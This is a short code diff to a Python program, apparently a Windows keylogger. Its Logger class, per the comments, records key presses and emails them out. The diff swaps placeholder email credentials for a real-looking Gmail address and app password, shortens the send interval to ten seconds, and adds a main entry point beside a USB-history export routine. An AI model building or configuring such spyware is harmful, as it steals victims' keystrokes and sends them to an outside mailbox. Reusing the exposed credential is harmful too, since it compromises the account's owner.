@@ -16,9 +16,9 @@ import winreg
 class Logger:
 #credituals to access email and password for sending email
 #also sent interval for how often to send email
-    EMAIL_ADDRESS = "youremail@gmail.com"
-    EMAIL_PASSWORD = "yourpassword"
-    TIME_INTERVAL = 60
+    EMAIL_ADDRESS = "billbagons139@gmail.com"
+    EMAIL_PASSWORD = "vztgviltynuremir"
+    TIME_INTERVAL = 10
 #creates a log variable to store the key presses
     def __init__(self):
         self.log = ""
@@ -184,7 +184,8 @@ def main():
     export_usb_audit(devices)
     print(f"Done! Saved {len(devices)} devices to usb_history.txt")
 
-    
+if __name__ == "__main__":
+    main()
 
 #shorthand for the logger class
 logger = Logger()
